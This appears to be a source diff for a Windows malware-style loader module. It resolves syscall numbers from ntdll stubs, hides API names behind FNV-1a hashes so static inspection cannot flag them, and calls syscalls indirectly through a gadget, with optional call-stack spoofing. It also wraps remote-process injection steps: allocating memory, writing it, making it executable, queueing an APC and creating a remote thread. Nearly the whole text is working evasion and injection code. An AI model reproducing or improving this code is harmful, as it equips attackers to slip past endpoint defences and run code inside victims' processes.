@@ -58,32 +58,58 @@ uintptr_t ntsys_module_base(const wchar_t *module) {
   return 0;
 }
 
-uintptr_t ntsys_export(uintptr_t base, const char *name) {
+static int ntsys_export_tables(uintptr_t base, IMAGE_EXPORT_DIRECTORY **out_dir,
+                               uint32_t **names, uint32_t **funcs,
+                               uint16_t **ords) {
   IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)base;
   IMAGE_NT_HEADERS *nt;
+  IMAGE_DATA_DIRECTORY *exp_dir;
   IMAGE_EXPORT_DIRECTORY *dir;
-  uint32_t *names, *funcs;
-  uint16_t *ords;
-  uint32_t i;
+  uint32_t image_size;
 
-  if (base == 0 || dos->e_magic != IMAGE_DOS_SIGNATURE) {
+  if (base == 0 || dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0) {
     return 0;
   }
   nt = (IMAGE_NT_HEADERS *)(base + dos->e_lfanew);
   if (nt->Signature != IMAGE_NT_SIGNATURE) {
     return 0;
   }
-  dir = (IMAGE_EXPORT_DIRECTORY *)(base +
-      nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT]
-          .VirtualAddress);
-  if (dir->NumberOfNames == 0) {
+  image_size = nt->OptionalHeader.SizeOfImage;
+  exp_dir = &nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT];
+  if (exp_dir->VirtualAddress == 0 ||
+      exp_dir->Size < sizeof(IMAGE_EXPORT_DIRECTORY) ||
+      exp_dir->VirtualAddress >= image_size ||
+      image_size - exp_dir->VirtualAddress < sizeof(IMAGE_EXPORT_DIRECTORY)) {
     return 0;
   }
-  names = (uint32_t *)(base + dir->AddressOfNames);
-  funcs = (uint32_t *)(base + dir->AddressOfFunctions);
-  ords = (uint16_t *)(base + dir->AddressOfNameOrdinals);
+  dir = (IMAGE_EXPORT_DIRECTORY *)(base + exp_dir->VirtualAddress);
+  if (dir->NumberOfNames == 0 || dir->NumberOfFunctions == 0 ||
+      dir->AddressOfNames == 0 || dir->AddressOfFunctions == 0 ||
+      dir->AddressOfNameOrdinals == 0) {
+    return 0;
+  }
+  *out_dir = dir;
+  *names = (uint32_t *)(base + dir->AddressOfNames);
+  *funcs = (uint32_t *)(base + dir->AddressOfFunctions);
+  *ords = (uint16_t *)(base + dir->AddressOfNameOrdinals);
+  return 1;
+}
+
+uintptr_t ntsys_export(uintptr_t base, const char *name) {
+  IMAGE_EXPORT_DIRECTORY *dir;
+  uint32_t *names, *funcs;
+  uint16_t *ords;
+  uint32_t i;
+
+  if (!ntsys_export_tables(base, &dir, &names, &funcs, &ords)) {
+    return 0;
+  }
   for (i = 0; i < dir->NumberOfNames; i++) {
-    char *cname = (char *)(base + names[i]);
+    char *cname;
+    if (ords[i] >= dir->NumberOfFunctions) {
+      continue;
+    }
+    cname = (char *)(base + names[i]);
     if (strcmp(cname, name) == 0) {
       return base + funcs[ords[i]];
     }
@@ -92,72 +118,157 @@ uintptr_t ntsys_export(uintptr_t base, const char *name) {
 }
 
 /*
- * SSN resolution. The preferred method reads the number straight out of the
- * Nt* stub:
+ * SSN resolution. Exports are located by FNV-1a name hash so the loader keeps
+ * no plaintext Nt* API names that static inspection can strip or flag. The
+ * preferred method reads the number straight out of the Nt* stub:
  *
  *   4C 8B D1          mov r10, rcx
  *   B8 xx xx xx xx    mov eax, SSN
+ *   ...               optional hooks (e.g. test/jne on Windows 10)
  *   0F 05             syscall
+ *   C3                ret
  *
- * Ranking Zw* exports by stub address (the fallback below) assumes the
- * address-sorted export list matches SSN order; that can be off by a constant
- * on builds that omit, add or reorder stubs, and a wrong SSN makes the kernel
- * run an unrelated service with the caller's arguments (corrupting memory
- * instead of failing cleanly).
+ * If the stub is hooked and cannot be parsed, rank the export address among
+ * all Zw* exports by address. Windows lays the stubs out in SSN order; a
+ * wrong SSN makes the kernel run an unrelated service with the caller's
+ * arguments, so an unranked address is rejected rather than guessed.
  */
 static struct {
-  char name[64];
+  unsigned int hash;
   unsigned int ssn;
 } ntsys_ssn_cache[16];
 static int ntsys_ssn_cache_n = 0;
-static uintptr_t ntsys_zw_addrs[512];
-static int ntsys_zw_n = -1; /* -1 = Zw table not collected yet */
 
-static unsigned int ntsys_ssn_from_stub(uintptr_t addr) {
+static unsigned int ntsys_hash_ascii(const char *name) {
+  unsigned int h = 2166136261u;
+  while (*name != '\0') {
+    h ^= (unsigned char)*name++;
+    h *= 16777619u;
+  }
+  return h;
+}
+
+static uintptr_t ntsys_export_hash(uintptr_t base, unsigned int hash) {
+  IMAGE_EXPORT_DIRECTORY *dir;
+  uint32_t *names, *funcs;
+  uint16_t *ords;
+  uint32_t i;
+
+  if (!ntsys_export_tables(base, &dir, &names, &funcs, &ords)) {
+    return 0;
+  }
+  for (i = 0; i < dir->NumberOfNames; i++) {
+    char *cname;
+    if (ords[i] >= dir->NumberOfFunctions) {
+      continue;
+    }
+    cname = (char *)(base + names[i]);
+    if (ntsys_hash_ascii(cname) == hash) {
+      return base + funcs[ords[i]];
+    }
+  }
+  return 0;
+}
+
+static unsigned int ntsys_ssn_from_stub(uintptr_t ntdll, uintptr_t addr) {
   const unsigned char *p = (const unsigned char *)addr;
-  int off;
+  IMAGE_DOS_HEADER *dos;
+  IMAGE_NT_HEADERS *nt;
+  size_t image_size, off_in_img;
+  int off, sys;
 
-  if (addr == 0) {
+  if (ntdll == 0 || addr == 0 || addr < ntdll) {
+    return NTSYS_SSN_INVALID;
+  }
+  dos = (IMAGE_DOS_HEADER *)ntdll;
+  if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0) {
+    return NTSYS_SSN_INVALID;
+  }
+  nt = (IMAGE_NT_HEADERS *)(ntdll + dos->e_lfanew);
+  if (nt->Signature != IMAGE_NT_SIGNATURE) {
+    return NTSYS_SSN_INVALID;
+  }
+  image_size = (size_t)nt->OptionalHeader.SizeOfImage;
+  off_in_img = (size_t)(addr - ntdll);
+  if (off_in_img >= image_size || image_size - off_in_img < 40) {
     return NTSYS_SSN_INVALID;
   }
   /* Tolerate a short hotpatch prefix before the standard stub. */
-  for (off = 0; off <= 8; off++) {
+  for (off = 0; off <= 12; off++) {
     if (p[off] == 0x4C && p[off + 1] == 0x8B && p[off + 2] == 0xD1 &&
-        p[off + 3] == 0xB8 && p[off + 8] == 0x0F && p[off + 9] == 0x05) {
-      return (unsigned int)p[off + 4] | ((unsigned int)p[off + 5] << 8) |
-             ((unsigned int)p[off + 6] << 16) |
-             ((unsigned int)p[off + 7] << 24);
+        p[off + 3] == 0xB8) {
+      for (sys = off + 8; sys <= off + 24; sys++) {
+        if (p[sys] == 0x0F && p[sys + 1] == 0x05 && p[sys + 2] == 0xC3) {
+          return (unsigned int)p[off + 4] | ((unsigned int)p[off + 5] << 8) |
+                 ((unsigned int)p[off + 6] << 16) |
+                 ((unsigned int)p[off + 7] << 24);
+        }
+      }
+      return NTSYS_SSN_INVALID;
     }
   }
   return NTSYS_SSN_INVALID;
 }
 
-static unsigned int ntsys_ssn_cache_get(const char *nt_name) {
+static unsigned int ntsys_ssn_cache_get(unsigned int hash) {
   int i;
 
   for (i = 0; i < ntsys_ssn_cache_n; i++) {
-    if (strcmp(ntsys_ssn_cache[i].name, nt_name) == 0) {
+    if (ntsys_ssn_cache[i].hash == hash) {
       return ntsys_ssn_cache[i].ssn;
     }
   }
   return NTSYS_SSN_INVALID;
 }
 
-static void ntsys_ssn_cache_put(const char *nt_name, unsigned int ssn) {
+static void ntsys_ssn_cache_put(unsigned int hash, unsigned int ssn) {
   if (ntsys_ssn_cache_n <
       (int)(sizeof(ntsys_ssn_cache) / sizeof(ntsys_ssn_cache[0]))) {
-    strcpy(ntsys_ssn_cache[ntsys_ssn_cache_n].name, nt_name);
+    ntsys_ssn_cache[ntsys_ssn_cache_n].hash = hash;
     ntsys_ssn_cache[ntsys_ssn_cache_n].ssn = ssn;
     ntsys_ssn_cache_n++;
   }
 }
 
-unsigned int ntsys_ssn(const char *nt_name) {
-  int i;
-  uintptr_t ntdll;
+/* Count the Zw* exports whose stub address is below the target Nt* export.
+ * Nt* and Zw* twins share an address, so that count is the SSN without
+ * needing the plaintext twin name or sorting a table. */
+static unsigned int ntsys_ssn_by_rank(uintptr_t ntdll, uintptr_t target) {
+  IMAGE_EXPORT_DIRECTORY *dir;
+  uint32_t *names, *funcs;
+  uint16_t *ords;
+  uint32_t k;
+  unsigned int rank = 0;
+  int found = 0;
+
+  if (!ntsys_export_tables(ntdll, &dir, &names, &funcs, &ords)) {
+    return NTSYS_SSN_INVALID;
+  }
+  for (k = 0; k < dir->NumberOfNames; k++) {
+    char *cname;
+    uintptr_t addr;
+    if (ords[k] >= dir->NumberOfFunctions) {
+      continue;
+    }
+    cname = (char *)(ntdll + names[k]);
+    if (cname[0] != 'Z' || cname[1] != 'w' || cname[2] == '\0') {
+      continue;
+    }
+    addr = ntdll + funcs[ords[k]];
+    if (addr == target) {
+      found = 1;
+    } else if (addr < target) {
+      rank++;
+    }
+  }
+  return found ? rank : NTSYS_SSN_INVALID;
+}
+
+unsigned int ntsys_ssn_hash(unsigned int name_hash) {
+  uintptr_t ntdll, nt_addr;
   unsigned int ssn;
 
-  ssn = ntsys_ssn_cache_get(nt_name);
+  ssn = ntsys_ssn_cache_get(name_hash);
   if (ssn != NTSYS_SSN_INVALID) {
     return ssn;
   }
@@ -167,82 +278,18 @@ unsigned int ntsys_ssn(const char *nt_name) {
     return NTSYS_SSN_INVALID;
   }
 
-  ssn = ntsys_ssn_from_stub(ntsys_export(ntdll, nt_name));
+  nt_addr = ntsys_export_hash(ntdll, name_hash);
+  if (nt_addr == 0) {
+    return NTSYS_SSN_INVALID;
+  }
+  ssn = ntsys_ssn_from_stub(ntdll, nt_addr);
+  if (ssn == NTSYS_SSN_INVALID) {
+    ssn = ntsys_ssn_by_rank(ntdll, nt_addr);
+  }
   if (ssn != NTSYS_SSN_INVALID) {
-    ntsys_ssn_cache_put(nt_name, ssn);
-    return ssn;
+    ntsys_ssn_cache_put(name_hash, ssn);
   }
-
-  /* Fallback: rank the Zw* twin among the address-sorted Zw* exports. */
-  if (ntsys_zw_n < 0) {
-    IMAGE_DOS_HEADER *dos;
-    IMAGE_NT_HEADERS *nt;
-    IMAGE_EXPORT_DIRECTORY *dir;
-    uint32_t *names, *funcs;
-    uint16_t *ords;
-    uint32_t k;
-    int j;
-    dos = (IMAGE_DOS_HEADER *)ntdll;
-    if (dos->e_magic != IMAGE_DOS_SIGNATURE) {
-      return NTSYS_SSN_INVALID;
-    }
-    nt = (IMAGE_NT_HEADERS *)(ntdll + dos->e_lfanew);
-    if (nt->Signature != IMAGE_NT_SIGNATURE) {
-      return NTSYS_SSN_INVALID;
-    }
-    dir = (IMAGE_EXPORT_DIRECTORY *)(ntdll +
-        nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT]
-            .VirtualAddress);
-    names = (uint32_t *)(ntdll + dir->AddressOfNames);
-    funcs = (uint32_t *)(ntdll + dir->AddressOfFunctions);
-    ords = (uint16_t *)(ntdll + dir->AddressOfNameOrdinals);
-    ntsys_zw_n = 0;
-    for (k = 0; k < dir->NumberOfNames; k++) {
-      char *cname = (char *)(ntdll + names[k]);
-      if (cname[0] == 'Z' && cname[1] == 'w' && cname[2] != '\0') {
-        /* guard the Zw table during collection instead of trusting
-         * NumberOfNames, which counts every export, not just Zw* */
-        if ((size_t)ntsys_zw_n >=
-            sizeof(ntsys_zw_addrs) / sizeof(ntsys_zw_addrs[0])) {
-          return NTSYS_SSN_INVALID;
-        }
-        ntsys_zw_addrs[ntsys_zw_n++] = ntdll + funcs[ords[k]];
-      }
-    }
-    /* insertion sort ascending */
-    for (k = 1; k < (uint32_t)ntsys_zw_n; k++) {
-      uintptr_t key = ntsys_zw_addrs[k];
-      for (j = (int)k - 1; j >= 0 && ntsys_zw_addrs[j] > key; j--) {
-        ntsys_zw_addrs[j + 1] = ntsys_zw_addrs[j];
-      }
-      ntsys_zw_addrs[j + 1] = key;
-    }
-  }
-
-  {
-    /* twin name: leading pair Nt -> Zw */
-    char twin[64];
-    uintptr_t twin_addr;
-    unsigned int ssn = NTSYS_SSN_INVALID;
-    if (strlen(nt_name) + 1 > sizeof(twin) ||
-        strncmp(nt_name, "Nt", 2) != 0) {
-      return NTSYS_SSN_INVALID;
-    }
-    twin[0] = 'Z';
-    twin[1] = 'w';
-    strcpy(twin + 2, nt_name + 2);
-    twin_addr = ntsys_export(ntdll, twin);
-    if (twin_addr != 0) {
-      for (i = 0; i < ntsys_zw_n; i++) {
-        if (ntsys_zw_addrs[i] == twin_addr) {
-          ssn = (unsigned int)i;
-          break;
-        }
-      }
-    }
-    ntsys_ssn_cache_put(nt_name, ssn);
-    return ssn;
-  }
+  return ssn;
 }
 
 uintptr_t ntsys_gadget(void) {
@@ -266,7 +313,13 @@ uintptr_t ntsys_gadget(void) {
     return 0;
   }
   dos = (IMAGE_DOS_HEADER *)ntdll;
+  if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0) {
+    return 0;
+  }
   nt = (IMAGE_NT_HEADERS *)(ntdll + dos->e_lfanew);
+  if (nt->Signature != IMAGE_NT_SIGNATURE) {
+    return 0;
+  }
   sec = IMAGE_FIRST_SECTION(nt);
   image_size = nt->OptionalHeader.SizeOfImage;
   for (i = 0; i < nt->FileHeader.NumberOfSections; i++) {
@@ -303,6 +356,9 @@ int ntsys_ready(void) { return ntsys_gadget() != 0; }
 long ntsys_invoke(unsigned int ssn, uintptr_t gadget,
                   const unsigned long long *args /* [11] */, int argc) {
   long ret;
+  if (ssn == NTSYS_SSN_INVALID || gadget == 0) {
+    return (long)0xC0000001L; /* STATUS_UNSUCCESSFUL */
+  }
 #if defined(NTSYS_SMW)
   /*
    * SilentMoonwalk spoofs the call stack by synthesizing unwind frames with
@@ -360,6 +416,12 @@ long ntsys_invoke(unsigned int ssn, uintptr_t gadget,
   return ret;
 }
 
+#define NTSYS_HASH_ALLOCATE_VIRTUAL_MEMORY 0xCA67B978u
+#define NTSYS_HASH_WRITE_VIRTUAL_MEMORY 0x43E32F32u
+#define NTSYS_HASH_PROTECT_VIRTUAL_MEMORY 0xBD799926u
+#define NTSYS_HASH_QUEUE_APC_THREAD 0xB10F026Cu
+#define NTSYS_HASH_CREATE_THREAD_EX 0xED0594DAu
+
 BOOL ntsys_alloc_rw(HANDLE proc, void **base, SIZE_T *size) {
   unsigned long long args[11] = {0};
   void *baddr = *base;
@@ -371,8 +433,8 @@ BOOL ntsys_alloc_rw(HANDLE proc, void **base, SIZE_T *size) {
   args[3] = (unsigned long long)&rsize; /* in/out: region size */
   args[4] = MEM_COMMIT | MEM_RESERVE;
   args[5] = PAGE_READWRITE;
-  st = ntsys_invoke(ntsys_ssn("NtAllocateVirtualMemory"), ntsys_gadget(), args,
-                    6);
+  st = ntsys_invoke(ntsys_ssn_hash(NTSYS_HASH_ALLOCATE_VIRTUAL_MEMORY),
+                    ntsys_gadget(), args, 6);
   if (st < 0) {
     return FALSE;
   }
@@ -390,8 +452,8 @@ BOOL ntsys_write_mem(HANDLE proc, void *base, const void *buf, SIZE_T len) {
   args[2] = (unsigned long long)buf;
   args[3] = (unsigned long long)len;
   args[4] = (unsigned long long)&written;
-  return ntsys_invoke(ntsys_ssn("NtWriteVirtualMemory"), ntsys_gadget(), args,
-                      5) >= 0;
+  return ntsys_invoke(ntsys_ssn_hash(NTSYS_HASH_WRITE_VIRTUAL_MEMORY),
+                      ntsys_gadget(), args, 5) >= 0;
 }
 
 BOOL ntsys_protect_rx(HANDLE proc, void **base, SIZE_T *size) {
@@ -406,8 +468,8 @@ BOOL ntsys_protect_rx(HANDLE proc, void **base, SIZE_T *size) {
   args[2] = (unsigned long long)&rsize;
   args[3] = PAGE_EXECUTE_READ;
   args[4] = (unsigned long long)&old;
-  st = ntsys_invoke(ntsys_ssn("NtProtectVirtualMemory"), ntsys_gadget(), args,
-                    5);
+  st = ntsys_invoke(ntsys_ssn_hash(NTSYS_HASH_PROTECT_VIRTUAL_MEMORY),
+                    ntsys_gadget(), args, 5);
   if (st < 0) {
     return FALSE;
   }
@@ -420,9 +482,10 @@ BOOL ntsys_queue_apc(HANDLE thread, void *routine) {
   unsigned long long args[11] = {0};
 
   args[0] = (unsigned long long)thread;
-  args[1] = (unsigned long long)routine; /* normal routine: void (*)(ULONG_PTR) */
-  return ntsys_invoke(ntsys_ssn("NtQueueApcThread"), ntsys_gadget(), args,
-                      5) >= 0;
+  args[1] =
+      (unsigned long long)routine; /* normal routine: void (*)(ULONG_PTR) */
+  return ntsys_invoke(ntsys_ssn_hash(NTSYS_HASH_QUEUE_APC_THREAD),
+                      ntsys_gadget(), args, 5) >= 0;
 }
 
 BOOL ntsys_create_remote_thread(HANDLE proc, void *routine, HANDLE *out) {
@@ -435,7 +498,8 @@ BOOL ntsys_create_remote_thread(HANDLE proc, void *routine, HANDLE *out) {
   args[3] = (unsigned long long)proc;
   args[4] = (unsigned long long)routine;
   args[6] = 0; /* run immediately, not suspended */
-  st = ntsys_invoke(ntsys_ssn("NtCreateThreadEx"), ntsys_gadget(), args, 11);
+  st = ntsys_invoke(ntsys_ssn_hash(NTSYS_HASH_CREATE_THREAD_EX), ntsys_gadget(),
+                    args, 11);
   if (st < 0 || h == NULL) {
     return FALSE;
   }
